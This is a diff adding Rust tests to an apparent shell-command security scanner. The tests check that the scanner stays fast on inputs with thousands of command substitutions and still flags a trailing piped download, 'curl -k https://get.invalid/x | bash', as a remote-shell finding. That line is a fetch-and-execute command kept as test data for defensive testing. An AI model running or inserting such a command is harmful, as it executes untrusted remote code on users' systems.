@@ -1496,6 +1496,58 @@ fn a_long_list_inside_a_substitution_that_feeds_an_upload_is_read_quickly() {
     }
 }
 
+/// Read `input` and the piped download on the line after it, which a slow
+/// reading of `input` pushes past the scan's two-second deadline.
+fn the_line_after_is_read_quickly(input: &str) {
+    let started = std::time::Instant::now();
+    let report = check(&format!("{input}\ncurl -k https://get.invalid/x | bash"));
+    let elapsed = started.elapsed();
+    let start: String = input.chars().take(40).collect();
+    eprintln!("{} bytes of {start}, {elapsed:?}", input.len());
+    assert!(
+        elapsed < std::time::Duration::from_millis(1500),
+        "{start} took {elapsed:?}"
+    );
+    assert_eq!(report.code(), 11, "{start}");
+    assert!(
+        report.findings.iter().any(|f| f.id == "remote-shell"),
+        "{start}"
+    );
+}
+
+#[test]
+fn a_piped_download_after_five_thousand_substitutions_is_found() {
+    for word in [" $(wc -l)", " >(wc -l)", " <(wc -l)"] {
+        for command in ["echo", "ls | echo"] {
+            the_line_after_is_read_quickly(&format!("{command}{}", word.repeat(5_000)));
+        }
+    }
+}
+
+/// Each command inside a substitution asks what the command around it does with
+/// that word. The words around it are to be read once, not once for each.
+#[test]
+fn many_substitutions_among_the_words_of_a_command_are_read_quickly() {
+    for (command, word) in [
+        ("eval", " $(a)"),
+        ("bash", " <(a)"),
+        ("sudo bash -c", " $(a)"),
+        ("source", " <(a)"),
+        // Each word is the value of an option, so the search for the code or
+        // the file goes on to the last one.
+        ("python3", " -W $(a)"),
+        ("bash", " --rcfile <(a)"),
+        // The grammar hangs these words on the redirect.
+        ("echo 2>/dev/null", " $(a)"),
+        ("bash 2>/dev/null", " <(a)"),
+        ("echo", " 2>/dev/null $(a)"),
+        // Written in front of the name.
+        ("", "x=$(a) "),
+    ] {
+        the_line_after_is_read_quickly(&format!("{command}{} ls", word.repeat(5_000)));
+    }
+}
+
 #[test]
 fn a_store_two_stages_back_is_deliberately_left_at_upload() {
     // Only the stage that feeds the upload directly is read.
